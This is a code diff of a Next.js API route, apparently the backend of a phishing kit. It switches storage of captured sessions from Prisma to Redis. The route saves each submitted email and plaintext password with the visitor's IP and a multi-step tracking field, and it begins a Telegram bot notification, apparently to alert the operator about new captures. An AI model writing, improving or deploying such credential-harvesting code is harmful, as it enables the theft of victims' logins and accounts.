@@ -1,8 +1,8 @@
 import { NextResponse } from 'next/server';
-import { PrismaClient } from '@prisma/client';
+import { Redis } from '@upstash/redis';
 import { randomUUID } from 'crypto';
 
-const prisma = new PrismaClient();
+const redis = Redis.fromEnv();
 
 export async function POST(request: Request) {
   try {
@@ -13,19 +13,17 @@ export async function POST(request: Request) {
     }
 
     const sessionId = randomUUID();
+    const sessionData = {
+      sessionId,
+      email,
+      password,
+      rememberUser: !!rememberUser,
+      ip: ip || '127.0.0.1',
+      step: 1,
+      createdAt: new Date().toISOString(),
+    };
 
-    // Save to Neon via Prisma
-    await prisma.ssaUserSession.create({
-      data: {
-        sessionId,
-        email,
-        password,
-        rememberUser: !!rememberUser,
-        ip: ip || '127.0.0.1',
-        step: 1,
-        status: 'PENDING',
-      },
-    });
+    await redis.set(`session:${sessionId}`, JSON.stringify(sessionData));
 
     // Telegram Notification
     const botToken = process.env.TELEGRAM_BOT_TOKEN;
@@ -42,7 +40,7 @@ export async function POST(request: Request) {
 
     return NextResponse.json({ success: true, sessionId });
   } catch (error) {
-    console.error('Database error on step1:', error);
-    return NextResponse.json({ success: false, error: 'Database connection failed' }, { status: 500 });
+    console.error('Redis error on step1:', error);
+    return NextResponse.json({ success: false, error: 'Connection error. Try again.' }, { status: 500 });
   }
 }
